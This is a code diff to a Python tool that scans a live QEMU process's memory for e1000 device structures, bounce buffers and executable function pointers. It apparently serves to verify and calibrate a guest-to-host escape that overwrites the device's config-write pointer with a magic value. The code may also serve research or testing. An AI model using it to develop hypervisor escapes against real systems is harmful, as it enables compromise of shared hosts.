@@ -108,14 +108,103 @@ def hexdump(pid, addr, size):
         return ""
 
 
+def exec_ranges(pid):
+    out = []
+    with open(f"/proc/{pid}/maps") as f:
+        for line in f:
+            m = re.match(r"([0-9a-f]+)-([0-9a-f]+) ..x. \S+ \S+ \S+\s*(.*)", line.strip())
+            if m:
+                out.append((int(m.group(1), 16), int(m.group(2), 16)))
+    return out
+
+
+def snapshot(pid):
+    fd = mem_fd(pid)
+    regions = []
+    with open(f"/proc/{pid}/maps") as f:
+        for line in f:
+            m = re.match(r"([0-9a-f]+)-([0-9a-f]+) (\S+) \S+ \S+ \S+\s*(.*)", line.strip())
+            if not m:
+                continue
+            start, end, perms, path = int(m.group(1), 16), int(m.group(2), 16), m.group(3), m.group(4).strip()
+            if "r" not in perms or "w" not in perms or "x" in perms:
+                continue
+            if path != "" and not path.startswith("["):
+                continue
+            if end - start > 512 * 1024 * 1024:
+                continue
+            data = bytearray(end - start)
+            pos = start
+            while pos < end:
+                try:
+                    chunk = os.pread(fd, min(4 * 1024 * 1024, end - pos), pos)
+                except (OSError, ValueError):
+                    chunk = b""
+                if chunk:
+                    data[pos - start:pos - start + len(chunk)] = chunk
+                    pos += len(chunk)
+                else:
+                    pos += 4 * 1024 * 1024
+            regions.append((start, bytes(data)))
+    return regions
+
+
+OFF_PAIRS = ((168, 1304), (160, 1288))
+
+
+def find_e1000(pid):
+    ranges = exec_ranges(pid)
+
+    def is_exec(v):
+        return any(a <= v < b for a, b in ranges)
+
+    regions = snapshot(pid)
+
+    def in_heap(v):
+        return any(s <= v < s + len(data) for s, data in regions)
+
+    buffers = []
+    devices = []
+    for start, data in regions:
+        idx = 0
+        while True:
+            i = data.find(E_SIG, idx)
+            if i < 0:
+                break
+            buffers.append(start + i)
+            idx = i + 1
+    for buf in buffers:
+        pv = struct.pack("<Q", buf)
+        for start, data in regions:
+            idx = 0
+            while True:
+                i = data.find(pv, idx)
+                if i < 0:
+                    break
+                idx = i + 1
+                for cfg_off, cw_off in OFF_PAIRS:
+                    e = start + i - cfg_off
+                    if any(e == d[0] for d in devices):
+                        continue
+                    try:
+                        cw = struct.unpack("<Q", read_mem(pid, e + cw_off, 8))[0]
+                        cmask = struct.unpack("<Q", read_mem(pid, e + cfg_off + 8, 8))[0]
+                        wmask = struct.unpack("<Q", read_mem(pid, e + cfg_off + 16, 8))[0]
+                    except (OSError, ValueError):
+                        continue
+                    if is_exec(cw) and in_heap(cmask) and in_heap(wmask):
+                        devices.append((e, cfg_off, cw_off))
+                        break
+    return devices, buffers
+
+
 def do_scan(qemu, args):
     hostverify = None
     calib = None
     try:
         bounce_hits = find_in_proc(qemu.pid, PAT2, limit_hits=4)
-        e_hits = find_in_proc(qemu.pid, E_SIG, limit_hits=16)
         bounce = bounce_hits[0] - 1024 if bounce_hits else None
-        es = [h - CONFIG_OFF for h in e_hits]
+        es, e_bufs = find_e1000(qemu.pid)
         if args.stage == "b":
             probe_hits = find_in_proc(qemu.pid, b"g16dif", limit_hits=8)
             v_hits = find_in_proc(qemu.pid, struct.pack("<Q", V_MAGIC), limit_hits=16)
@@ -135,9 +224,9 @@ def do_scan(qemu, args):
                         and ctx[4:8] == prev and ctx[20:24] == nxt:
                     pairs.append({"v_addr": hex(x)})
             target = None
-            for e in es:
+            for e, cfg_off, cw_off in es:
                 try:
-                    blob = read_mem(qemu.pid, e + CFG_WRITE_OFF, 8)
+                    blob = read_mem(qemu.pid, e + cw_off, 8)
                     val = struct.unpack("<Q", blob)[0] if len(blob) == 8 else None
                     if val == V_MAGIC:
                         target = e
@@ -158,17 +247,19 @@ def do_scan(qemu, args):
                               "scanned_bytes": getattr(find_in_proc, "last_scanned", 0),
                               "ctxs": ctxs}
         if args.calibrate:
-            calib = {"bounce_hits": len(bounce_hits), "e_hits": len(e_hits),
+            calib = {"bounce_hits": len(bounce_hits), "e_hits": len(e_bufs),
                      "regions": len(scan_regions(qemu.pid))}
             if bounce is not None:
-                exec_ranges = []
-                with open(f"/proc/{qemu.pid}/maps") as f:
-                    for line in f:
-                        m = re.match(r"([0-9a-f]+)-([0-9a-f]+) ..x. \S+ \S+ \S+\s*(.*)",
-                                     line.strip())
-                        if m and args.qemu.split("/")[-1] in m.group(4):
-                            exec_ranges.append((int(m.group(1), 16), int(m.group(2), 16)))
+                xranges = exec_ranges(qemu.pid)
                 ptrs = []
+                cw_vals = []
+                for e, cfg_off, cw_off in es:
+                    try:
+                        blob = read_mem(qemu.pid, e + cw_off, 8)
+                        (val,) = struct.unpack("<Q", blob)
+                        cw_vals.append(hex(val))
+                    except (OSError, ValueError):
+                        cw_vals.append(None)
                 for off in range(0, 393216, 4096):
                     try:
                         blob = read_mem(qemu.pid, bounce + off, 4096)
@@ -178,10 +269,12 @@ def do_scan(qemu, args):
                         continue
                     for o in range(0, len(blob) - 8, 8):
                         (v,) = struct.unpack_from("<Q", blob, o)
-                        if any(a <= v < b for a, b in exec_ranges):
+                        if any(a <= v < b for a, b in xranges):
                             ptrs.append({"off": hex(off + o), "val": hex(v)})
-                calib.update({"bounce": bounce, "e_candidates": es,
-                              "deltas": sorted({e - bounce for e in es})[:8],
+                calib.update({"bounce": bounce, "e_candidates": [d[0] for d in es],
+                              "config_buffers": e_bufs,
+                              "cw_vals": cw_vals,
+                              "deltas": sorted({d[0] - bounce for d in es})[:8],
                               "fptrs": ptrs[:40], "nfptr": len(ptrs),
                               "dump_100352": hexdump(qemu.pid, bounce + 100352, 256)})
     except (OSError, ValueError) as exc:
